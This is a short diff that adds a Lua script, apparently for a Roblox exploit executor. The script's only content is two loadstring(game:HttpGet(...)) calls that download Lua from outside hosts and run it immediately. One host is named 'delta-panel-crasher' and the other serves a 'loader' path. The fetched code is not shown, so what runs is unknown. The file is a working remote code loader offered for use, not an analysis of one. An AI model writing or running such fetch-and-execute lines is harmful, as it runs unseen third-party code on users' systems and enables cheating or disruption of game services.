@@ -1,0 +1,5 @@
+loadstring(game:HttpGet("https://delta-panel-crasher.delta-panel-crasher.workers.dev/l/4be275bbf612a19328ca62d6a88f159bd7c42026eafd24ed.lua"))()
+
+task.wait(2)
+
+loadstring(game:HttpGet("https://api.polsec.net/loader/40f22db7c1421302/9313711b4fa0ef67", true))()
